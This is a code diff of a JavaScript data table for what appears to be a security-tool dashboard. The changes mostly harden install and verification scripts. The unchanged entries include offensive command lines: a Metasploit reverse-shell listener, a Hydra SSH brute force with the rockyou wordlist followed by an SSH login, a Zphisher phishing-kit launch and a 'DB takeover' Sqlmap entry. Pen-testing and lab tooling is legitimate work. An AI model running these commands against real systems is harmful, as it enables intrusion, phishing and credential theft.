@@ -400,7 +400,7 @@
             "radare2":    { setup: `sudo apt-get update && (sudo apt-get install -y radare2 || (sudo apt-get install -y git make gcc && sudo mkdir -p /opt/radare2 && sudo chown -R $USER:$USER /opt/radare2 && git clone --depth 1 https://github.com/radareorg/radare2.git /opt/radare2/src && /opt/radare2/src/sys/install.sh))`, verify: `r2 -v | head -n 1` },
             "ghidra":     { setup: `sudo apt-get update && sudo apt-get install -y default-jdk binutils ghidra`, verify: `if command -v ghidra >/dev/null 2>&1; then command -v ghidra; elif dpkg-query -s ghidra 2>/dev/null | grep -q "install ok installed"; then echo "Ghidra package installed"; else echo "[WARN] Ghidra is not installed; Radare2 is a separate tool."; exit 1; fi` },
             "zphisher":   { setup: `sudo apt-get update && sudo apt-get install -y git curl php unzip openssh-client && sudo mkdir -p /opt/zphisher && sudo chown -R $USER:$USER /opt/zphisher && git clone --depth 1 https://github.com/htr-tech/zphisher.git /opt/zphisher/repo && chmod +x /opt/zphisher/repo/zphisher.sh`, verify: `php -v | head -n 1 && test -x /opt/zphisher/repo/zphisher.sh` },
-            "hydra":      { setup: `sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev`, verify: `hydra -h | head -n 2` },
+            "hydra":      { setup: `sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev && (test -f /usr/share/wordlists/rockyou.txt || (test -f /usr/share/wordlists/rockyou.txt.gz && sudo gunzip -k /usr/share/wordlists/rockyou.txt.gz))`, verify: `hydra -h | head -n 2` },
             "john":       { setup: `sudo apt-get update && sudo apt-get install -y john`, verify: `dpkg-query -s john 2>/dev/null; john --list=build-info 2>&1 | head -n 2` },
             "hashcat":    { setup: `sudo apt-get update && sudo apt-get install -y hashcat ocl-icd-libopencl1 opencl-headers`, verify: `hashcat --version` },
             "nikto":      { setup: `sudo apt-get update && sudo apt-get install -y nikto perl libnet-ssleay-perl`, verify: `nikto -Version | head -n 2` },
@@ -414,7 +414,7 @@
         };
 
         const dxVerifyById = {
-            0:  "test -f ./dx08_query.py && python3 --version; echo 'DX08 local files checked'",
+            0:  "test -f ./dx08_query.py || { echo '[ERR] dx08_query.py missing'; exit 1; }; python3 --version",
             1:  "msfconsole --version && msfdb status",
             2:  "sqlmap --version",
             3:  "php -v | head -n 1 && test -x /opt/zphisher/repo/zphisher.sh",
@@ -433,7 +433,7 @@
             16: "command -v sliver-client || command -v sliver",
             17: "ip tuntap help >/dev/null 2>&1 && echo 'TUN support OK'",
             18: "command -v impacket-GetNPUsers || command -v GetNPUsers",
-            19: "test -x ./mythic-cli && ./mythic-cli version",
+            19: "test -x ./mythic-cli && ./mythic-cli version || { echo '[ERR] Mythic app not installed; clone its-a-feature/Mythic and build mythic-cli'; exit 1; }",
             20: "nxc --version",
             21: "command -v ghidra || (dpkg-query -s ghidra 2>/dev/null | grep -q \"install ok installed\")",
             22: "certipy --version",
@@ -471,7 +471,7 @@
             54: "klist --version 2>&1 | head -n 2",
             55: "ufw version",
             56: "aws --version",
-            57: "docker --version",
+            57: "(command -v docker >/dev/null && docker --version) || (command -v podman >/dev/null && podman --version)",
             58: "sshd -V 2>&1 | head -n 1",
             59: "sha256sum --version | head -n 1",
             60: "strings --version | head -n 1",
@@ -580,7 +580,12 @@
             const base = key ? dxToolContract[key].setup : item.setup;
             const runCmd = dxRunById[item.id] || item.exploit || '';
             const verifyCmd = dxVerifyById[item.id] || '';
+            const strictHeader = [
+                'set -euo pipefail',
+                'export DEBIAN_FRONTEND=noninteractive'
+            ].join('\n');
             return (
+                strictHeader + '\n' +
                 base +
                 (runCmd ? "\n\n# [RUN AFTER INSTALL]\n" + runCmd : '') +
                 (verifyCmd ? "\n\n# [INSTALL VERIFICATION]\n" + verifyCmd : '')
@@ -598,7 +603,7 @@
               exploit: "# Run AI Knowledge Core Surface Audit\npython3 dx08_query.py --target \"enterprise-target.local\" --audit",
               impact: "# Exporting AI analysis summary\n./dx08_ai --report-generate --output ./audit_summary.json" },
             { id: 1, theater: 'red', code: "MSF", color: "#ff2a51", category: "[RED-TEAM ATTACK MATRIX]", filter: "EXPLOIT", name: "01. Metasploit C2 & Attack Analysis",
-              setup: "# [INSTALLATION: Metasploit Framework]\nsudo apt-get update && (sudo apt-get install -y metasploit-framework postgresql || echo \"[FALLBACK] Kali repo required for metasploit-framework\") && (sudo systemctl enable --now postgresql && sudo msfdb init || true)",
+              setup: "# [INSTALLATION: Metasploit Framework]\nsudo apt-get update && (sudo apt-get install -y metasploit-framework postgresql || echo \"[FALLBACK] Kali repo required for metasploit-framework\") && sudo systemctl enable --now postgresql && sudo msfdb init",
               exploit: "msfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j -z",
               impact: "sessions -i 1\nsysinfo\ngetuid" },
             { id: 2, theater: 'black', code: "SQL", color: "#ff9100", category: "EXPLOITATION & DATABASE TAKEOVER", filter: "EXPLOIT", name: "02. Sqlmap DB Takeover Guide",
@@ -610,7 +615,7 @@
               exploit: "bash /opt/zphisher/repo/zphisher.sh",
               impact: "ls -la /opt/zphisher/repo/.server/www 2>/dev/null || true" },
             { id: 4, theater: 'black', code: "HYD", color: "#ffea00", category: "CREDENTIAL HARVESTING & SOCIAL ENG", filter: "CRACK", name: "04. THC Hydra Bruteforce Matrix",
-              setup: "sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev && (sudo apt-get install -y wordlists || true)",
+              setup: "sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev && (test -f /usr/share/wordlists/rockyou.txt || (test -f /usr/share/wordlists/rockyou.txt.gz && sudo gunzip -k /usr/share/wordlists/rockyou.txt.gz)) && (sudo apt-get install -y wordlists || true)",
               exploit: "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -f -V",
               impact: "ssh admin@10.10.10.25" },
             { id: 5, theater: 'black', code: "JOHN", color: "#00f2ff", category: "HASH CRACKING DIVISION", filter: "CRACK", name: "05. John the Ripper Hash Guide",
@@ -724,7 +729,7 @@
               setup: `sudo apt-get update && (sudo apt-get install -y kerbrute || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/ropnop/kerbrute@latest)) && ${GO_PATH_ENSURE}`,
               exploit: "kerbrute version", impact: "journalctl -u krb5kdc -n 10 2>/dev/null || true" },
             { id: 34, theater: 'black', code: "OPH", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "34. Ophcrack Table Audit",
-              setup: "sudo apt-get update && sudo apt-get install -y ophcrack-cli ophcrack || echo '[FALLBACK] Use hashcat mode 1000'",
+              setup: "sudo apt-get update && sudo apt-get install -y ophcrack-cli ophcrack",
               exploit: "ophcrack -h 2>&1 | head -n 5", impact: "testparm -s 2>/dev/null | grep -i lm || true" },
             { id: 35, theater: 'black', code: "OBJ", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "35. Objdump Section Audit", setup: "sudo apt-get update && sudo apt-get install -y binutils", exploit: "objdump -h /tmp/target.bin", impact: "sha256sum /tmp/target.bin" },
             { id: 36, theater: 'white', code: "TET", color: "#00f2ff", category: "RUNTIME DEFENSE", filter: "RECON", name: "36. Tetragon Policy Check", setup: "command -v tetra >/dev/null || curl -fsSL https://raw.githubusercontent.com/cilium/tetragon/main/install.sh | sudo bash", exploit: "tetra status", impact: "kubectl get tracingpolicies 2>/dev/null || true" },
@@ -737,7 +742,7 @@
             { id: 41, theater: 'red', code: "SCT", color: "#ff2a51", category: "CLOUD POSTURE", filter: "RECON", name: "41. ScoutSuite Check", setup: "sudo apt-get update && sudo apt-get install -y python3-venv && sudo mkdir -p /opt/scout && sudo chown -R $USER:$USER /opt/scout && python3 -m venv /opt/scout/.venv && /opt/scout/.venv/bin/pip install -q scoutsuite", exploit: "/opt/scout/.venv/bin/scout --version", impact: "ls -la /tmp/scout 2>/dev/null || true" },
             { id: 42, theater: 'red', code: "TRV", color: "#ff2a51", category: "CONTAINER HARDENING", filter: "LATERAL", name: "42. Trivy Image Audit", setup: "sudo apt-get update && (sudo apt-get install -y trivy || (curl -sfL https://raw.githubusercontent.com/aquasecurity/trivy/main/contrib/install.sh | sudo sh -s -- -b /usr/local/bin))", exploit: "trivy image --severity HIGH alpine:latest", impact: "docker images --digests 2>/dev/null || true" },
             { id: 43, theater: 'black', code: "FLK", color: "#ff9100", category: "AUTH & LOCKOUT AUDIT", filter: "CRACK", name: "43. Faillock Counter Check", setup: "sudo apt-get update && sudo apt-get install -y libpam-modules", exploit: "faillock --user lab_user", impact: "grep deny /etc/security/faillock.conf" },
-            { id: 44, theater: 'black', code: "ARG", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "44. Argon2 Benchmark", setup: "sudo apt-get update && (sudo apt-get install -y argon2 || sudo apt-get install -y cryptsetup-bin)", exploit: "echo test | argon2 salt -id -t 2 -m 15 -p 2", impact: "argon2 --help 2>&1 | head -n 3" },
+            { id: 44, theater: 'black', code: "ARG", color: "#ff9100", category: "HASH & KDF HYGIENE", filter: "CRACK", name: "44. Argon2 Benchmark", setup: "sudo apt-get update && sudo apt-get install -y argon2", exploit: "echo test | argon2 salt -id -t 2 -m 15 -p 2", impact: "argon2 --help 2>&1 | head -n 3" },
             { id: 45, theater: 'black', code: "RDF", color: "#ff9100", category: "BINARY ANALYSIS", filter: "RECON", name: "45. Readelf Header Check", setup: "sudo apt-get update && sudo apt-get install -y binutils", exploit: "readelf -d /tmp/target.bin", impact: "readelf -h /tmp/target.bin" },
             { id: 46, theater: 'black', code: "OSSL", color: "#ff9100", category: "PKI GOVERNANCE", filter: "EXPLOIT", name: "46. OpenSSL Chain Check", setup: "sudo apt-get update && sudo apt-get install -y openssl", exploit: "openssl s_client -connect lab.local:443 </dev/null", impact: "openssl version" },
             { id: 47, theater: 'black', code: "JWT", color: "#ff9100", category: "TOKEN HYGIENE", filter: "EXPLOIT", name: "47. JQ Token Inspect", setup: "sudo apt-get update && sudo apt-get install -y jq", exploit: "echo '{}' | jq .", impact: "date -u" },
